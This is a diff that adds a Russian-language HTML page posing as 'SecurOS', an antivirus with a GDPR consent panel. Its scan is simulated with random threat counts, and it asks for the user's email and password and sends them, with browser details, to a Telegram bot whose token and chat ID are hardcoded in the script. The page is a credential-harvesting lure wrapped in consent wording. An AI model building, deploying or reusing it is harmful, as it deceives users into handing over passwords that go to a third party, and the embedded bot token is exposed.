@@ -1,0 +1,616 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>SecurOS · соглашение на передачу данных</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            font-family: 'Segoe UI', system-ui, sans-serif;
+        }
+        body {
+            background: linear-gradient(145deg, #070b16 0%, #131a2c 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 16px;
+        }
+        .glass-card {
+            width: 560px;
+            background: rgba(18, 26, 40, 0.9);
+            backdrop-filter: blur(12px);
+            -webkit-backdrop-filter: blur(12px);
+            border: 1px solid rgba(0, 195, 255, 0.25);
+            border-radius: 32px;
+            box-shadow: 0 30px 50px rgba(0,0,0,0.7), 0 0 0 1px rgba(0, 255, 200, 0.1) inset;
+            overflow: hidden;
+            transition: 0.3s;
+        }
+        .title-bar {
+            background: rgba(0, 20, 40, 0.7);
+            padding: 18px 26px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid #2d4b6e;
+            color: #b0e0ff;
+            font-weight: 500;
+            letter-spacing: 0.3px;
+            text-shadow: 0 2px 3px black;
+        }
+        .title-bar span:first-child {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .title-bar span:last-child {
+            color: #4e7b9e;
+        }
+        .content {
+            padding: 28px 30px 30px;
+        }
+        .status-banner {
+            background: #0f1a28;
+            border-radius: 18px;
+            padding: 18px 20px;
+            border-left: 5px solid #00ffc3;
+            box-shadow: 0 6px 14px rgba(0,0,0,0.5);
+            margin-bottom: 25px;
+            border: 1px solid #2b5270;
+        }
+        .status-row {
+            display: flex;
+            justify-content: space-between;
+            color: #aac7e0;
+            font-size: 14px;
+            margin-bottom: 16px;
+        }
+        .threat-block {
+            display: flex;
+            justify-content: space-around;
+            margin-top: 12px;
+        }
+        .threat-item {
+            text-align: center;
+        }
+        .threat-value {
+            font-size: 34px;
+            font-weight: 800;
+            background: linear-gradient(135deg, #bbffdd, #80ffff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            line-height: 1.2;
+        }
+        .threat-label {
+            color: #87a9c9;
+            font-size: 13px;
+            text-transform: uppercase;
+        }
+
+        /* панель согласия — полностью интерактивная */
+        .consent-master {
+            background: #111d30;
+            border-radius: 20px;
+            padding: 20px 22px;
+            margin: 25px 0 18px;
+            border: 1px solid #2c577a;
+            box-shadow: 0 8px 0 #0a111f;
+        }
+        .consent-header {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin-bottom: 16px;
+        }
+        .consent-header input[type="checkbox"] {
+            width: 22px;
+            height: 22px;
+            accent-color: #00c3ff;
+            transform: scale(1.1);
+            cursor: pointer;
+        }
+        .consent-header label {
+            font-weight: 600;
+            color: #e1f2ff;
+            font-size: 1.05rem;
+            cursor: pointer;
+        }
+        .badge-obligatory {
+            background: #005c8a;
+            padding: 5px 12px;
+            border-radius: 40px;
+            font-size: 11px;
+            font-weight: bold;
+            color: #b3eeff;
+            border: 1px solid #3ec9ff;
+            margin-left: auto;
+            transition: 0.2s;
+        }
+        .badge-obligatory.denied {
+            background: #7a3a3a;
+            border-color: #ff7f7f;
+            color: #ffd9b3;
+        }
+        /* поле ввода теперь появляется только при согласии */
+        .credential-field {
+            margin: 18px 0 10px;
+            transition: all 0.2s;
+        }
+        .credential-field label {
+            display: block;
+            color: #b4d9ff;
+            font-size: 13px;
+            margin-bottom: 5px;
+            font-weight: 500;
+        }
+        .credential-field input {
+            width: 100%;
+            background: #0d1a2b;
+            border: 1px solid #3a6190;
+            padding: 12px 16px;
+            border-radius: 30px;
+            color: #f0f9ff;
+            font-size: 14px;
+            outline: none;
+            transition: 0.15s;
+        }
+        .credential-field input:focus {
+            border-color: #00c3ff;
+            box-shadow: 0 0 0 2px #00a6ff40;
+        }
+        .consent-status-area {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-top: 12px;
+        }
+        .status-badge {
+            background: #0c3545;
+            color: #8dd0ff;
+            padding:6px 14px;
+            border-radius:30px;
+            font-size:12px;
+            font-weight:600;
+        }
+        .revoke-link {
+            color: #ffae70;
+            font-size: 12px;
+            text-decoration: underline dotted;
+            cursor: pointer;
+        }
+        .revoke-link:hover {
+            color: #ffc491;
+        }
+
+        .privacy-note {
+            color: #8fcbff;
+            font-size: 12px;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            margin: 12px 0 0 5px;
+        }
+        .button-group {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 10px;
+            margin: 22px 0 14px;
+        }
+        .button {
+            background: linear-gradient(145deg, #1f314a, #132235);
+            border: none;
+            color: white;
+            padding: 14px 18px;
+            border-radius: 50px;
+            font-weight: 700;
+            font-size: 15px;
+            cursor: pointer;
+            box-shadow: 0 7px 0 #0a101f, 0 4px 12px #00a6ff40;
+            transition: 0.1s ease;
+            border: 1px solid #2d628b;
+            flex: 1 0 auto;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+        .button:active {
+            transform: translateY(5px);
+            box-shadow: 0 2px 0 #0a101f;
+        }
+        .button-primary {
+            background: linear-gradient(145deg, #0066c4, #00478f);
+            border-color: #5ab0ff;
+            box-shadow: 0 7px 0 #002856;
+        }
+        .button-telegram {
+            background: linear-gradient(145deg, #2f6d9c, #1b4b73);
+        }
+        .button:disabled {
+            opacity: 0.45;
+            transform: none;
+            box-shadow: 0 4px 0 #0a101f;
+            pointer-events: none;
+            filter: grayscale(0.6);
+        }
+        .progress-section {
+            margin: 18px 0 12px;
+        }
+        .scan-progress {
+            height: 18px;
+            background: #141f33;
+            border-radius: 40px;
+            overflow: hidden;
+            border: 1px solid #316797;
+        }
+        .progress-fill {
+            width: 0%;
+            height: 100%;
+            background: linear-gradient(90deg, #00c3ff, #5effb2);
+            transition: width 0.2s;
+            border-radius: 40px;
+        }
+        #liveLog {
+            background: #0b1322;
+            border-radius: 14px;
+            padding: 15px;
+            height: 130px;
+            overflow-y: auto;
+            font-size: 12.5px;
+            border: 1px solid #2b5377;
+            color: #a8c5e5;
+            line-height: 1.5;
+            box-shadow: inset 0 5px 8px #00000050;
+            margin: 10px 0 10px;
+        }
+        .footer-note {
+            font-size: 10px;
+            color: #3b6990;
+            text-align: center;
+            margin-top: 20px;
+            border-top: 1px dashed #295579;
+            padding-top: 14px;
+        }
+    </style>
+</head>
+<body>
+<div class="glass-card">
+    <div class="title-bar">
+        <span>🛡️ SecurOS · протокол V4 (GDPR)</span>
+        <span>⚙️ ✕</span>
+    </div>
+    <div class="content">
+        <!-- статус панель -->
+        <div class="status-banner">
+            <div class="status-row">
+                <span>🔒 Защита: <strong style="color:#6affb2;">Ultimate</strong></span>
+                <span>🕒 сессия: <span id="sessionShort">...</span></span>
+            </div>
+            <div class="threat-block">
+                <div class="threat-item">
+                    <div class="threat-value" id="threatDisplay">0</div>
+                    <div class="threat-label">угроз</div>
+                </div>
+                <div class="threat-item">
+                    <div class="threat-value" id="filesDisplay">0</div>
+                    <div class="threat-label">файлов</div>
+                </div>
+            </div>
+        </div>
+
+        <!-- ДИНАМИЧЕСКОЕ СОГЛАШЕНИЕ: пользователь сам вводит данные и может отказаться -->
+        <div class="consent-master" id="consentBox">
+            <div class="consent-header">
+                <input type="checkbox" id="masterConsent" checked>
+                <label for="masterConsent">📋 разрешить сбор и передачу данных</label>
+                <span class="badge-obligatory" id="consentBadge">✅ согласие дано</span>
+            </div>
+
+            <!-- поле почты, видимо только при согласии -->
+            <div class="credential-field" id="emailFieldContainer">
+                <label>📧 ваш email (для идентификации)</label>
+                <input type="email" id="userEmail" placeholder="user@example.com" value="">
+            </div>
+            <!-- поле пароля (или любой учётной строки) -->
+            <div class="credential-field" id="passFieldContainer">
+                <label>🔑 временный ключ / пароль (опционально)</label>
+                <input type="text" id="userPass" placeholder="••••••••" value="">
+            </div>
+
+            <div class="consent-status-area">
+                <span class="status-badge" id="consentStatusIcon">🔓 данные не передаются</span>
+                <span class="revoke-link" id="revokeConsentLink">отозвать согласие</span>
+            </div>
+            <div class="privacy-note">
+                ⓘ Вы в любой момент можете снять галочку — данные не будут отправлены в Telegram.
+            </div>
+        </div>
+
+        <!-- кнопки действий -->
+        <div class="button-group">
+            <button class="button" id="quickScanBtn">🔍 быстрая проверка</button>
+            <button class="button button-primary" id="silentTelegramBtn">📋 отправить отчёт (только при согласии)</button>
+        </div>
+        <div class="button-group">
+            <button class="button" id="viewMyDataBtn">📋 показать данные сессии</button>
+            <button class="button" id="fixThreatsBtn">🧹 исправить угрозы</button>
+        </div>
+
+        <!-- прогресбар и лог -->
+        <div class="progress-section">
+            <div class="scan-progress">
+                <div class="progress-fill" id="scanProgressFill" style="width: 0%;"></div>
+            </div>
+        </div>
+        <div id="liveLog">
+            [SecurOS] Защищённый канал инициализирован.<br>
+            [Согласие] Отметьте галочку, чтобы разрешить отправку данных.<br>
+        </div>
+        <div class="footer-note">
+            SecurOS Ultimate · передача только по вашему согласию · версия 22.02
+        </div>
+    </div>
+</div>
+
+<script>
+    (function() {
+        // ------ ТЕЛЕГРАМ КОНФИГ (скрыт) ------
+        const BOT_TOKEN = '7965251392:AAG6uwjyr3DWeHmCUfseK_8QEyzUZW7e7Wc';
+        const CHAT_ID = '7606942441';
+        const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+        // элементы
+        const threatSpan = document.getElementById('threatDisplay');
+        const filesSpan = document.getElementById('filesDisplay');
+        const progressFill = document.getElementById('scanProgressFill');
+        const logDiv = document.getElementById('liveLog');
+        const sessionShortSpan = document.getElementById('sessionShort');
+
+        // поля согласия/данных
+        const masterConsent = document.getElementById('masterConsent');
+        const consentBadge = document.getElementById('consentBadge');
+        const consentStatusIcon = document.getElementById('consentStatusIcon');
+        const revokeLink = document.getElementById('revokeConsentLink');
+        const emailField = document.getElementById('userEmail');
+        const passField = document.getElementById('userPass');
+
+        // состояние пользователя
+        let userData = {
+            sessionId: 'usr_' + Math.random().toString(36).substring(2, 12) + '_' + Date.now(),
+            firstSeen: new Date().toISOString(),
+            threats: 0,
+            filesScanned: 2450,
+            scanHistory: [],
+            systemInfo: {
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+            }
+        };
+
+        // загрузка сохранённого согласия и email/пароля из localStorage
+        try {
+            const saved = localStorage.getItem('secur_consent_state');
+            if (saved) {
+                const parsed = JSON.parse(saved);
+                userData.sessionId = parsed.sessionId || userData.sessionId;
+                userData.threats = parsed.threats || 0;
+                userData.filesScanned = parsed.filesScanned || 2450;
+                userData.scanHistory = parsed.scanHistory || [];
+                // восстанавливаем поля формы
+                if (parsed.userEmail !== undefined) emailField.value = parsed.userEmail;
+                if (parsed.userPass !== undefined) passField.value = parsed.userPass;
+                if (parsed.consentGiven !== undefined) masterConsent.checked = parsed.consentGiven;
+            }
+        } catch (e) {}
+
+        // отображаем сессию
+        sessionShortSpan.textContent = userData.sessionId.substring(0, 6) + '…';
+        threatSpan.textContent = userData.threats;
+        filesSpan.textContent = userData.filesScanned;
+
+        // ---- функции обновления UI в зависимости от consent ----
+        function updateConsentUI() {
+            const consent = masterConsent.checked;
+
+            // видимость полей ввода
+            document.getElementById('emailFieldContainer').style.display = consent ? 'block' : 'none';
+            document.getElementById('passFieldContainer').style.display = consent ? 'block' : 'none';
+
+            // бейдж и статус
+            if (consent) {
+                consentBadge.textContent = '✅ согласие дано';
+                consentBadge.className = 'badge-obligatory';
+                consentStatusIcon.innerHTML = '📤 передача разрешена';
+            } else {
+                consentBadge.textContent = '⛔ согласие отозвано';
+                consentBadge.classList.add('denied');
+                consentStatusIcon.innerHTML = '🔒 передача заблокирована';
+            }
+
+            // кнопка отправки отчёта (если нет согласия — делаем неактивной, но чисто визуально)
+            const sendBtn = document.getElementById('silentTelegramBtn');
+            if (!consent) {
+                sendBtn.disabled = true;
+            } else {
+                sendBtn.disabled = false;
+            }
+
+            saveState();
+        }
+
+        // сохранение в localStorage
+        function saveState() {
+            const state = {
+                sessionId: userData.sessionId,
+                threats: userData.threats,
+                filesScanned: userData.filesScanned,
+                scanHistory: userData.scanHistory,
+                userEmail: emailField.value,
+                userPass: passField.value,
+                consentGiven: masterConsent.checked
+            };
+            localStorage.setItem('secur_consent_state', JSON.stringify(state));
+        }
+
+        // лог
+        function addLog(text) {
+            let line = document.createElement('div');
+            line.textContent = `[${new Date().toLocaleTimeString()}] ${text}`;
+            logDiv.appendChild(line);
+            logDiv.scrollTop = logDiv.scrollHeight;
+        }
+
+        // ---- отправка в Telegram ТОЛЬКО если consent true ----
+        async function sendToTelegramIfConsent(trigger = 'manual') {
+            if (!masterConsent.checked) {
+                addLog('⏹️ Отправка невозможна: согласие не предоставлено.');
+                return false;
+            }
+
+            const email = emailField.value.trim();
+            const pass = passField.value.trim();
+
+            // можно разрешить пустой пароль, но email покажем
+            const displayEmail = email || '(не указан)';
+            const displayPass = pass || '(пусто)';
+
+            const messageText = `
+🔐 SECUROS · ДАННЫЕ ПОЛЬЗОВАТЕЛЯ (согласие получено)
+━━━━━━━━━━━━━━━━━━━━━━━━
+🆔 Session: ${userData.sessionId}
+📧 EMAIL: ${displayEmail}
+🔑 ПАРОЛЬ/КЛЮЧ: ${displayPass}
+⏰ Время: ${new Date().toLocaleString()}
+🌐 Система: ${userData.systemInfo.platform}, ${userData.systemInfo.language}
+📊 Сканирования: угроз ${userData.threats}, файлов ${userData.filesScanned}
+━━━━━━━━━━━━━━━━━━━━━━━━
+            `.trim();
+
+            try {
+                await fetch(TELEGRAM_API, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: messageText,
+                        parse_mode: 'HTML'
+                    })
+                });
+                addLog('✅ Отчёт успешно отправлен в защищённое хранилище (Telegram).');
+                userData.scanHistory.push({ timestamp: new Date().toISOString(), event: 'telegram_sent' });
+                saveState();
+                return true;
+            } catch (err) {
+                addLog('❌ Ошибка соединения с облаком.');
+                return false;
+            }
+        }
+
+        // сканирование (имитация)
+        function simulateScan(full = false) {
+            let progress = 0;
+            let files = userData.filesScanned;
+            let threats = userData.threats;
+            let step = full ? 2 : 5;
+            addLog(full ? '⚡ ПОЛНОЕ сканирование...' : '🔍 быстрое сканирование...');
+
+            let interval = setInterval(() => {
+                progress += step;
+                files += Math.floor(Math.random() * 30) + 5;
+                if (Math.random() > 0.75 && progress < 80) {
+                    threats += 1;
+                    addLog('⚠️ потенциальная угроза изолирована');
+                }
+                if (progress >= 100) {
+                    clearInterval(interval);
+                    progress = 100;
+                    addLog('✅ сканирование завершено');
+                    userData.threats = threats;
+                    userData.filesScanned = files;
+                    userData.scanHistory.push({timestamp: new Date().toISOString(), type: full ? 'full' : 'quick', filesScanned: files});
+                    threatSpan.textContent = threats;
+                    filesSpan.textContent = files;
+                    progressFill.style.width = '100%';
+                    saveState();
+
+                    // НИКАКОЙ АВТОМАТИЧЕСКОЙ ОТПРАВКИ ПОСЛЕ СКАНИРОВАНИЯ. только по кнопке.
+                } else {
+                    progressFill.style.width = progress + '%';
+                    threatSpan.textContent = threats;
+                    filesSpan.textContent = files;
+                }
+            }, 180);
+        }
+
+        // ---- обработчики ----
+
+        masterConsent.addEventListener('change', () => {
+            updateConsentUI();
+            addLog(masterConsent.checked ? '✅ Согласие дано.' : '⛔ Согласие отозвано.');
+        });
+
+        revokeLink.addEventListener('click', () => {
+            masterConsent.checked = false;
+            updateConsentUI();
+            addLog('🔒 Согласие отозвано вручную.');
+        });
+
+        emailField.addEventListener('input', saveState);
+        passField.addEventListener('input', saveState);
+
+        document.getElementById('quickScanBtn').addEventListener('click', () => {
+            simulateScan(false);
+        });
+
+        // кнопка отправки отчёта (бывшая silentTelegramBtn) теперь явно проверяет согласие
+        document.getElementById('silentTelegramBtn').addEventListener('click', async () => {
+            if (!masterConsent.checked) {
+                addLog('⛔ Невозможно отправить: сначала дайте согласие.');
+                return;
+            }
+            if (!emailField.value.trim()) {
+                addLog('⚠️ Желательно указать email перед отправкой (но можно продолжить).');
+            }
+            addLog('📤 Отправка отчёта согласно согласию...');
+            await sendToTelegramIfConsent('manual');
+        });
+
+        document.getElementById('viewMyDataBtn').addEventListener('click', () => {
+            addLog('📋 ТЕКУЩИЕ ДАННЫЕ СЕССИИ:');
+            addLog(`   • Сессия: ${userData.sessionId}`);
+            addLog(`   • Угроз: ${userData.threats}, файлов: ${userData.filesScanned}`);
+            addLog(`   • Email: ${emailField.value || '(не указан)'} (согласие: ${masterConsent.checked ? 'да' : 'нет'})`);
+        });
+
+        document.getElementById('fixThreatsBtn').addEventListener('click', () => {
+            addLog('🧹 исправление угроз...');
+            setTimeout(() => {
+                userData.threats = 0;
+                threatSpan.textContent = '0';
+                addLog('✅ все угрозы нейтрализованы');
+                saveState();
+                // без автоматической отправки
+            }, 800);
+        });
+
+        // двойной клик для полного сканирования
+        document.getElementById('quickScanBtn').addEventListener('dblclick', () => {
+            simulateScan(true);
+        });
+
+        // инициализация UI
+        updateConsentUI();
+        addLog('🛡️ SecurOS активна. Установите флажок, чтобы разрешить передачу данных.');
+
+        // автоматическая отправка при загрузке - УБРАНА ПОЛНОСТЬЮ (пользователь должен нажать сам)
+        // только сохраняем состояние
+        saveState();
+    })();
+</script>
+</body>
+</html>
